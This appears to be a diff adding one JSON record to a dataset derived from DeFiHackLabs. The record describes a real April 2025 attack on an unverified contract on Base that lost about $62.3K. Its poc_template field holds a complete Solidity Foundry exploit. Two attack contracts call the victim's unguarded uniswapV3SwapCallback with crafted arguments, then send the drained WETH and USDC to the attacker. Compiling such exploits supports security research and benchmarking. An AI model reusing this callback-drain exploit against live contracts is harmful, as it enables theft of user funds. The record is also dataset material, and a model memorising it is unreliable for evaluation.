@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20250401_unverified60",
+  "slug": "unverified6077_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Unverified_6077",
+  "attack_date": "2025-04-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Unverified_6077 - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : ~ ($62.3K)\n// Attacker : https://basescan.org/address/0x780e5cb8de79846f35541b700637057c9ddded68\n// Attack Contract : https://basescan.org/address/0x780e5cb8de79846f35541b700637057c9ddded68\n// Vulnerable Contract : https://basescan.org/address/0x607742a2adea4037020e11bb67cb98e289e3ec7d\n// Attack Tx : https://basescan.org/tx/0x1a6002d8aee205dff67cb2cdaf60569721655857d49ffe2ce81e10fde8c45946\n\n// @Analysis\n// Post-mortem : N/A\n// Twitter Guy : https://x.com/TenArmorAlert/status/1910662533607796887\n// Hacking God : N/A\n\naddress constant WETH_ADDR = 0x4200000000000000000000000000000000000006;\naddress constant USDC_ADDR = 0x833589fCD6eDb6E08f4c7C32D4f71b54bdA02913;\n\ncontract Unverified_6077_exp is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 28_791_090 - 1;\n\n    function setUp() public {\n        vm.createSelectFork(\"base\", blocknumToForkFrom);\n        // Change this to the target token to get token balance of,Keep it address 0 if its ETH that is gotten at the end of the exploit\n        fundingToken = WETH_ADDR;\n\n        vm.label(WETH_ADDR, \"WETH\");\n        vm.label(USDC_ADDR, \"USDC\");\n    }\n\n    function testExploit() public {\n        AttackContract attackContract = new AttackContract();\n        attackContract.start();\n        AttackContract2 attackContract2 = new AttackContract2();\n        attackContract2.start();\n\n        emit log_named_decimal_uint(\"WETH\", TokenHelper.getTokenBalance(WETH_ADDR, address(this)), 18);\n        emit log_named_decimal_uint(\"USDC\", TokenHelper.getTokenBalance(USDC_ADDR, address(this)), 6);\n    }\n\n    receive() external payable {}\n}\n\ncontract AttackContract {\n    address attacker;\n\n    constructor() {\n        attacker = msg.sender;\n    }\n\n    function start() public {\n        address unverified_6077 = 0x607742A2Adea4037020e11Bb67CB98E289E3eC7D;\n        IUniswapCallback(unverified_6077).uniswapV3SwapCallback(\n            -125_859_570_852_398,\n            22_510_000_000_000_000_000,\n            hex\"000000000000000000000000ddddf3d84a1e94036138cab7ff35d003c1207a7700000000000000000000000000000000000000000000000000005ad023c7e400\"\n        );\n\n        TokenHelper.transferToken(WETH_ADDR, attacker, TokenHelper.getTokenBalance(WETH_ADDR, address(this)));\n    }\n\n    function token1() external view returns (address) {\n        return WETH_ADDR;\n    }\n\n    receive() external payable {}\n}\n\ncontract AttackContract2 {\n    address attacker;\n\n    constructor() {\n        attacker = msg.sender;\n    }\n\n    function start() public {\n        address unverified_6077 = 0x607742A2Adea4037020e11Bb67CB98E289E3eC7D;\n        IUniswapCallback(unverified_6077).uniswapV3SwapCallback(\n            -125_859_570_852_398,\n            27_260_000_000,\n            hex\"000000000000000000000000ddddf3d84a1e94036138cab7ff35d003c1207a7700000000000000000000000000000000000000000000000000005ad023c7e400\"\n        );\n\n        TokenHelper.transferToken(USDC_ADDR, attacker, TokenHelper.getTokenBalance(USDC_ADDR, address(this)));\n    }\n\n    function token1() external view returns (address) {\n        return USDC_ADDR;\n    }\n\n    receive() external payable {}\n}\n\ninterface IUniswapCallback {\n    function uniswapV3SwapCallback(int256 amount0Delta, int256 amount1Delta, bytes calldata data) external;\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2025-04/Unverified_6077_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://x.com/TenArmorAlert/status/1910662533607796887"
+    ]
+  }
+}
